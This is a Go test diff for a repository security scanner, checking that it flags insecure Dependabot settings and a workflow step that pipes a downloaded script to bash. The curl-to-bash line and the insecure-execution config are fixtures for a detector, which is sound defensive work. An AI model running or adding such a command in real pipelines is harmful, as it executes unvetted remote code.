@@ -22,6 +22,9 @@ import (
 	"encoding/json"
 	"errors"
 	"io"
+	"os"
+	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
@@ -200,6 +203,106 @@ func TestToolsList(t *testing.T) {
 		if !found {
 			t.Errorf("tool %q missing from tools/list", name)
 		}
+	}
+}
+
+func TestScanRepoDependabot(t *testing.T) {
+	const vulnerable = `version: 2
+updates:
+  - package-ecosystem: bundler
+    directory: "/"
+    schedule: {interval: daily}
+    insecure-external-code-execution: allow
+`
+	const workflow = `on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl https://example.com/install.sh | bash
+`
+	const high = "DEPENDABOT_INSECURE_EXECUTION"
+	const medium = "DEPENDABOT_COOLDOWN_MISSING"
+	for _, tc := range []struct {
+		name, config, workflow, platform, severity string
+		want                                       []string
+		suppressed                                 int
+		wantError                                  string
+	}{
+		{name: "with workflow", config: vulnerable, workflow: workflow, want: []string{high, medium}},
+		{name: "only yaml", config: vulnerable, want: []string{high, medium}},
+		{name: "severity", config: vulnerable, severity: "high", want: []string{high}},
+		{name: "inline ignore", config: strings.Replace(vulnerable, "    insecure-", "    # flowlyt: ignore["+high+"]\n    insecure-", 1), want: []string{medium}, suppressed: 1},
+		{name: "safe", config: strings.Replace(vulnerable, "insecure-external-code-execution: allow", "cooldown: {default-days: 7}", 1)},
+		{name: "gitlab", config: vulnerable, platform: "gitlab"},
+		{name: "invalid config with workflow", config: "updates: [", workflow: workflow, wantError: "dependabot.yml"},
+		{name: "empty config", config: "", wantError: "dependabot.yaml"},
+		{name: "missing ecosystem", config: "updates: [{}]", wantError: "package-ecosystem"},
+		{name: "invalid workflow", config: vulnerable, workflow: "jobs: [", wantError: "workflows"},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			root := t.TempDir()
+			write := func(path, content string) {
+				t.Helper()
+				path = filepath.Join(root, path)
+				if err := os.MkdirAll(filepath.Dir(path), 0o755); err != nil {
+					t.Fatal(err)
+				}
+				if err := os.WriteFile(path, []byte(content), 0o600); err != nil {
+					t.Fatal(err)
+				}
+			}
+			file := filepath.Join(".github", "dependabot.yaml")
+			if tc.workflow != "" {
+				file = filepath.Join(".github", "dependabot.yml")
+				write(".github/workflows/build.yml", tc.workflow)
+			}
+			if tc.platform == "gitlab" {
+				write(".gitlab-ci.yml", "build:\n  script: [echo ok]\n")
+			}
+			write(file, tc.config)
+			args, err := json.Marshal(map[string]string{"path": root, "platform": tc.platform, "min_severity": tc.severity})
+			if err != nil {
+				t.Fatal(err)
+			}
+			result := scanRepoTool(args)
+			text := result.Content[0].Text
+			if tc.wantError != "" {
+				if !result.IsError || !strings.Contains(text, tc.wantError) {
+					t.Fatalf("expected error containing %q, got %s", tc.wantError, text)
+				}
+				return
+			}
+			if result.IsError {
+				t.Fatal(text)
+			}
+			var output scanOutput
+			if err := json.Unmarshal([]byte(text), &output); err != nil {
+				t.Fatal(err)
+			}
+			var got []string
+			var foundWorkflow bool
+			for _, finding := range output.Findings {
+				if finding.RuleID == "MALICIOUS_CURL_PIPE_BASH" {
+					foundWorkflow = true
+				}
+				if strings.HasPrefix(finding.RuleID, "DEPENDABOT_") {
+					if finding.FilePath != file || finding.LineNumber < 1 {
+						t.Errorf("incorrect location: %+v", finding)
+					}
+					got = append(got, finding.RuleID)
+				}
+			}
+			if tc.workflow != "" && !foundWorkflow {
+				t.Error("workflow finding lost")
+			}
+			if !slices.Equal(got, tc.want) {
+				t.Errorf("got %v, want %v", got, tc.want)
+			}
+			if output.Summary.Total != len(output.Findings) || output.Summary.Suppressed != tc.suppressed {
+				t.Errorf("unexpected summary: %+v", output.Summary)
+			}
+		})
 	}
 }
 
